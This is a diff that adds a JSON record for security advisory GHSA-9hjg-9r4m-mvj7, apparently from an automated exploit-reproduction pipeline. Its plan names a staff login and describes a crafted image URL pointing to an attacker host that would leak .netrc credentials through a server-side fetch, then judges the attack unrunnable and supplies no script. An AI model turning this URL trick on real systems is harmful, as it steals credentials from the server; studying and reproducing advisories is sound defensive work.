@@ -1,0 +1,9 @@
+{
+ "id": "GHSA-9hjg-9r4m-mvj7",
+ "source_sha256": "d1cca29f64ca91c1+059710024ca5a889e9d5d8245c09b0a629575567337f0a7bb4fc8abab7e4438e+ca25418d9cc10544b3199b098a1941f8a5a1e407b9193aa280590589a5280ff0+rules-3:packages-on-request",
+ "script": null,
+ "needs": "staff account",
+ "plan": "The only way into the vulnerable code is POST /products/{sku}/image-url (staff login alice/'correct horse'), whose link goes to media.fetch() using a requests.Session that reads .netrc. A link like http://victim.host:@attacker.host/ would send any .netrc credentials to a host the attacker controls, but ATTACKER_HOST is empty so the app cannot reach a server of ours. No shop endpoint echoes request headers, so the leak cannot be seen any other way; the source also shows no .netrc entry to leak.",
+ "entry": "POST /products/{sku}/image-url",
+ "packages": []
+}
